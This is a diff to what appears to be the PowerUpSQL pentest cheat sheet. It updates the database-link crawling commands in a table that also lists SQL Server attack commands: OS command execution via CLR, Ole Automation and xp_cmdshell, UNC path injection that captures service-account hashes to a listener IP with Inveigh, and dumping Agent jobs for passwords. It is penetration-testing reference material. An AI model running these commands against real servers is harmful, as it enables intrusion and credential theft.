@@ -35,9 +35,9 @@ Below is a list of some of the most common PowerUpSQL functions used during pent
 |Execute OS commands: CLR | `$Targets \| Invoke-SQLOSCLR -Verbose -Command "Whoami"`
 |Execute OS commands: Ole Automation Procedures | `$Targets \| Invoke-SQLOSOle -Verbose -Command "Whoami"`
 |Execute OS commands: External Scripting - R | `$Targets \| Invoke-SQLOSR -Verbose -Command "Whoami"`
-|Crawl database links|`Import-Module C:\PowerUpSQL-master\scripts\Get-SqlServerLinkCrawl.ps1`<br>`Get-SqlCrawl -Verbose -Instance SQLSERVER1\Instance1` 
-|Crawl database links and execute query|`Import-Module C:\PowerUpSQL-master\scripts\Get-SqlServerLinkCrawl.ps1` <br> `Get-SQLCrawl -instance "SQLSERVER1\Instance1" -Query "select name from master..sysdatabases"`
-|Crawl database links and execute OS command|`Import-Module C:\PowerUpSQL-master\scripts\Get-SqlServerLinkCrawl.ps1` <br> `Get-SQLCrawl -instance "SQLSERVER1\Instance1" -Query "exec master..xp_cmdshell 'whoami'"`
+|Crawl database links|`Get-SqlServerLinkCrawl -Verbose -Instance SQLSERVER1\Instance1` 
+|Crawl database links and execute query|`Get-SqlServerLinkCrawl -Verbose -Instance SQLSERVER1\Instance1 -Query "select name from master..sysdatabases"`
+|Crawl database links and execute OS command|`Get-SQLCrawl -instance "SQLSERVER1\Instance1" -Query "exec master..xp_cmdshell 'whoami'"`
 |UNC path injection |`Import-Module C:\PowerUpSQL-master\PowerUpSQL.psd1` <br> `Import-Module C:\PowerUpSQL-master\Scripts\Pending\Get-SQLServiceAccountPwHashes.ps1` <br> `Import-Module C:\PowerUpSQL-master\Scripts\3rdparty\Inveigh.ps1` <br> `Get-SQLServiceAccountPwHashes -Verbose -TimeOut 2 -CaptureIp 10.1.1.1`
 |Dump contents of Agent jobs. Often contain passwords. Verbose output includes job summary data.|`$Results = Get-SQLAgentJob -Verbose -Instance Server1\Instance1 -Username sa -Password 'P@ssword!' ` <br>or<br>`$Results = Get-SQLInstanceDomain -Verbose \| Get-SQLAgentJob -Verbose -Username sa -Password 'P@ssword!'`<br>`$Results \| Out-GridView`
 
